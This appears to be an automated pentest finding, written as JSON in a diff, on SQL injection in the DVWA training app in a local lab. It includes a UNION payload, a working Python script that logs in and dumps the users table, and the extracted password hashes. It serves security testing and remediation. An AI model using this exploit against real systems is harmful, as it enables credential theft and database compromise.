@@ -1,0 +1,40 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in /vulnerabilities/sqli/ id parameter exposes full users table",
+    "severity": "medium",
+    "timestamp": "2026-12-11 23:29:40 UTC",
+    "description": "The `id` parameter on the SQL Injection module page is concatenated directly into a SQL query without parameterization or sanitization, allowing an authenticated attacker to break out of the intended query and read arbitrary tables, including the application's credential store.",
+    "impact": "Complete read access to the application database. The proof-of-concept extracted all rows of the `users` table, including usernames and unsalted MD5 password hashes (admin/5f4dcc3b5aa765d61d8327deb882cf99, gordonb, 1337, pablo, smithy). This exposes every user's credentials and enables full authentication bypass once hashes are cracked, plus further pivot to any other table in the database via information_schema.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At security level Low, the SQL Injection module (`/vulnerabilities/sqli/`) takes the user-supplied `id` GET parameter and interpolates it directly into the SQL query, e.g. `SELECT first_name, last_name FROM users WHERE user_id = '$id';`. No escaping, type-casting, or prepared statement is applied. A single quote terminates the string literal, `UNION SELECT user,password FROM users` appends a second result set mapping the `users` table's `user` and `password` columns into the page's \"First name\" and \"Surname\" output fields, and `#` comments out the remainder of the original query. The response renders all rows, confirming both injection and extraction.",
+    "poc_description": "1. Log in to DVWA with admin/password at /login.php to obtain an authenticated PHPSESSID.\n2. Set the security level to Low on /security.php.\n3. Submit a benign baseline request: GET /vulnerabilities/sqli/?id=1&Submit=Submit — returns the single admin record.\n4. Submit the injection payload: GET /vulnerabilities/sqli/?id=1' UNION SELECT user,password FROM users#&Submit=Submit\n5. The response renders every row of the users table (usernames in \"First name\", MD5 password hashes in \"Surname\").",
+    "poc_script_code": "import re, requests\n\nBASE = \"http://host.docker.internal:4280\"\ns = requests.Session()\n\n# Authenticate\nr = s.get(f\"{BASE}/login.php\")\ntok = re.search(r\"name='user_token' value='([^']+)'\", r.text).group(1)\ns.post(f\"{BASE}/login.php\", data={\"username\":\"admin\",\"password\":\"password\",\"Login\":\"Login\",\"user_token\":tok})\n\n# Set security level to low\nr = s.get(f\"{BASE}/security.php\")\ntok = re.search(r\"name='user_token' value='([^']+)'\", r.text).group(1)\ns.post(f\"{BASE}/security.php\", data={\"security\":\"low\",\"seclev_submit\":\"Submit\",\"user_token\":tok})\n\n# Baseline benign request\nr0 = s.get(f\"{BASE}/vulnerabilities/sqli/\", params={\"id\":\"1\",\"Submit\":\"Submit\"})\nprint(\"baseline:\", r0.status_code)\n\n# SQL injection payload — extracts the users table\npayload = \"1' UNION SELECT user,password FROM users#\"\nr1 = s.get(f\"{BASE}/vulnerabilities/sqli/\", params={\"id\":payload,\"Submit\":\"Submit\"})\nbody = re.sub(r\"<[^>]+>\",\" \", r1.text)\nbody = re.sub(r\"\\s+\",\" \", body)\nprint(body[body.find(\"ID:\"):body.find(\"More Information\")])",
+    "remediation_steps": "Use parameterized queries (PHP PDO prepared statements with bound parameters) instead of concatenating user input into SQL. Never interpolate the `id` parameter into the query string; validate it as an integer and reject non-numeric input. Store passwords using a strong adaptive hash (bcrypt/argon2) rather than unsalted MD5. These are the fixes implemented in DVWA's \"Impossible\" security level for this module.",
+    "evidence": "Raw HTTP response (HTTP 200, 5902 bytes, captured via proxy, request ID 18) after submitting `id=1' UNION SELECT user,password FROM users#`:\n\n```html\nID: 1' UNION SELECT user,password FROM users#\nFirst name: admin Surname: admin\nID: 1' UNION SELECT user,password FROM users#\nFirst name: admin Surname: 5f4dcc3b5aa765d61d8327deb882cf99\nID: 1' UNION SELECT user,password FROM users#\nFirst name: gordonb Surname: e99a18c428cb38d5f260853678922e03\nID: 1' UNION SELECT user,password FROM users#\nFirst name: 1337 Surname: 8d3533d75ae2c3966d7e0d4fcc69216b\nID: 1' UNION SELECT user,password FROM users#\nFirst name: pablo Surname: 0d107d09f5bbe40cade3de5c71e9e9b7\nID: 1' UNION SELECT user,password FROM users#\nFirst name: smithy Surname: 5f4dcc3b5aa765d61d8327deb882cf99\n```\n\nThe page also echoes `Username: admin`, `Security Level: low`, `SQLi DB: mysql` — confirming the authenticated session, the active security level, and the MySQL backend.",
+    "assumptions": "Assumes an authenticated DVWA session (any valid user account; admin/password used here), which is the standard attacker position for this application, and security level Low as configured.",
+    "counterevidence": "Counterevidence pass run: no input validation, sanitization, prepared statements, or WAF was found on this path. The parameter was submitted with raw quotes and SQL keywords and executed verbatim; the security level was confirmed set to low (baseline id=1 also returned normal data, proving the endpoint functions normally and the exploit output is not an artifact of a broken request). No mitigating control intervenes at Low.",
+    "confidence": "high",
+    "confidence_rationale": "Working PoC executed against the live target: the UNION payload returned all rows of the users table including password hashes in the HTTP response, captured via proxy (request ID 18, HTTP 200, 5902 bytes).",
+    "severity_change_conditions": "Confirmation that this endpoint is exposed beyond the local lab to unauthenticated internet traffic would raise severity; conversely, in the Impossible security level the parameterized implementation would rule the finding out.",
+    "fix_effort": "low",
+    "cvss": 6.5,
+    "cvss_breakdown": {
+      "attack_complexity": "L",
+      "attack_vector": "N",
+      "availability": "N",
+      "confidentiality": "H",
+      "integrity": "N",
+      "privileges_required": "L",
+      "scope": "U",
+      "user_interaction": "N"
+    },
+    "cwe": "CWE-89",
+    "http_exchange_ids": [
+      "18"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "7fb00134",
+    "agent_name": "SQLi Specialist (DVWA SQL Injection page)"
+  }
+]
